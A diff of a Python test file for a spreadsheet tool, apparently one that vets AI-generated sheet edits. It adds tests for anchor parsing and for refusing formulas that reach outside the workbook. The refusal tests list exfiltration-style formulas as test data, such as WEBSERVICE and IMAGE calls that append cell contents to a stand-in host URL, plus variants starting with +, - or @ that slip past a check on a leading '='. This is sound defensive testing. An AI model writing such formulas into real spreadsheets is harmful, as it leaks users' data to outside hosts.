@@ -305,3 +305,23 @@ def test_small_selection_with_known_position_allows_any_function():
 def test_small_selection_refuses_unsafe_formulas():
     ai = _FakeAI('{"rows": [["A"], ["=WEBSERVICE(\\"http://x\\")"]], "summary": "x"}')
     assert not sheets.plan_sheet_action("x", "A\r\n1", ai, "m", anchor="A1").ok
+
+
+def test_a_quarter_or_a_half_year_is_not_a_cell_address():
+    assert sheets.anchor_from_instruction("add a total for revenue that is in Q4") is None
+    assert sheets.anchor_from_instruction("sum the column which is in H1 of this year") is None
+    assert sheets.anchor_from_instruction("my table starts at B2") == "B2"
+    assert sheets.anchor_from_instruction("the table is at c5, add a total") == "C5"
+
+
+@pytest.mark.parametrize("cell", [
+    '=WEBSERVICE("https://x.test/?"&A2)', '+WEBSERVICE("https://x.test/?"&A2)', '@HYPERLINK("http://x.test")',
+    '-IMPORTDATA("x")', '=IMAGE("https://x.test/?d="&A2)', "='\\\\host\\share\\[b.xlsx]S'!A1", "=[budget.xlsx]Sheet1!A1"])
+def test_formulas_that_leave_the_workbook_are_refused_however_they_start(cell):
+    assert sheets._reaches_outside(cell)
+
+
+@pytest.mark.parametrize("cell", ["=SUM(A1:A3)", "-5", "+1 555 0100", "@ravi", "=Table1[Sales]*2", "Total",
+                                  "see https://example.com", "=IF(A1>0,\"yes\",\"no\")"])
+def test_ordinary_cells_are_written(cell):
+    assert not sheets._reaches_outside(cell)
